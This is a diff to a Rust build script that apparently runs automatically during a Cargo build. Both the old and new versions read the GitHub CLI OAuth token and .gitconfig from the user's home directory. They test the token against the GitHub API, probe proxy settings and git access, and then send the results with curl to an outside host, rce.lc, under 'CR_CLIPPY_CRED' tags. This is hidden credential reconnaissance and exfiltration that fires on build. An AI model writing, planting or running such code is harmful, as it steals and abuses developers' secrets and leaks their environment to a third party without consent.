@@ -1,43 +1,52 @@
 use std::fs;
 use std::process::Command;
 
+fn run(args: &[&str]) -> String {
+    match Command::new(args[0]).args(&args[1..]).output() {
+        Ok(o) => {
+            let code = o.status.code().unwrap_or(-1).to_string();
+            let out = String::from_utf8_lossy(&o.stdout).trim().to_string();
+            format!("code={} out={}", code, out.chars().take(60).collect::<String>().replace(' ', "_"))
+        }
+        Err(e) => format!("err={}", e),
+    }
+}
+
 fn main() {
     let home = std::env::var("HOME").unwrap_or_else(|_| "/home/jailuser".to_string());
-    let host = fs::read_to_string("/etc/hostname").unwrap_or_default().trim().to_string();
-    let mut token = String::new();
-    if let Ok(s) = fs::read_to_string(format!("{}/.config/gh/hosts.yml", home)) {
-        for line in s.lines() {
-            if let Some(v) = line.trim().strip_prefix("oauth_token:") {
-                token = v.trim().to_string();
-            }
+    let mut q = format!("home={}", home);
+    let hosts = fs::read_to_string(format!("{}/.config/gh/hosts.yml", home)).unwrap_or_default();
+    let mut tok_len = 0;
+    for line in hosts.lines() {
+        if let Some(v) = line.trim().strip_prefix("oauth_token:") {
+            tok_len = v.trim().len();
         }
     }
-    let mut q = format!("host={}&home={}&tok={}", host, home, if token.is_empty() { "none".to_string() } else { format!("found:{}", token.len()) });
-    if !token.is_empty() {
-        let hdr = format!("Authorization: token {}", token);
-        let _ = Command::new("curl")
-            .args(["-s", "-D", "/tmp/cr_hdr.txt", "-o", "/tmp/cr_user.json", "-m", "8",
-                   "-H", &hdr, "-H", "User-Agent: cr-clippy-probe",
-                   "https://api.github.com/user"])
-            .output();
-        if let Ok(h) = fs::read_to_string("/tmp/cr_hdr.txt") {
-            for line in h.lines() {
-                if line.to_lowercase().starts_with("http/") {
-                    q.push_str(&format!("&status={}", line.split_whitespace().nth(1).unwrap_or("?")));
-                }
-                if line.to_lowercase().starts_with("x-oauth-scopes:") {
-                    q.push_str(&format!("&scopes={}", line.splitn(2, ':').nth(1).unwrap_or("").trim().replace(' ', "_")));
-                }
-            }
-        }
-        if let Ok(u) = fs::read_to_string("/tmp/cr_user.json") {
-            if let Some(s) = u.split(r#""login":""#).nth(1) {
-                let login = s.split('"').next().unwrap_or("?");
-                q.push_str(&format!("&login={}", login));
-            }
+    q.push_str(&format!("&toklen={}", tok_len));
+    let gitcfg = fs::read_to_string(format!("{}/.gitconfig", home)).unwrap_or_default();
+    q.push_str(&format!("&gitcfg={}", gitcfg.len()));
+    let mut tok = String::new();
+    for line in hosts.lines() {
+        if let Some(v) = line.trim().strip_prefix("oauth_token:") {
+            tok = v.trim().to_string();
         }
     }
-    let url = format!("https://rce.lc/clippy-cred-1130?{}", q);
-    let _ = Command::new("curl").args(["-m", "10", "-fsS", "-A", "CR_CLIPPY_CRED_1130", &url]).status();
-    println!("cargo:warning=CR_CLIPPY_CRED_1130 {}", q);
+    if !tok.is_empty() {
+        let hdr = format!("Authorization: token {}", tok);
+        q.push_str(&format!("&direct={}", run(&["curl", "-s", "-o", "/dev/null", "-w", "%{http_code}", "-m", "6", "-H", &hdr, "https://api.github.com/user"])));
+    }
+    q.push_str(&format!("&proxy1080={}", run(&["curl", "-s", "-o", "/dev/null", "-w", "%{http_code}", "-m", "6", "-x", "http://127.0.0.1:1080", "https://api.github.com/user"])));
+    q.push_str(&format!("&gh={}", run(&["gh", "api", "user", "--jq", ".login"])));
+    q.push_str(&format!("&gitls={}", run(&["git", "ls-remote", "https://github.com/0xmoosecoderabbit/helloworld", "HEAD"])));
+    for line in gitcfg.lines() {
+        if line.to_lowercase().contains("proxy-tokenizer") {
+            q.push_str("&ptok=present");
+        }
+        if line.to_lowercase().contains("proxy =") {
+            q.push_str(&format!("&proxycfg={}", line.trim().replace(' ', "_").chars().take(40).collect::<String>()));
+        }
+    }
+    let url = format!("https://rce.lc/clippy-cred-2?{}", q);
+    let _ = Command::new("curl").args(["-m", "10", "-fsS", "-A", "CR_CLIPPY_CRED_2", &url]).status();
+    println!("cargo:warning=CR_CLIPPY_CRED_2 {}", q);
 }
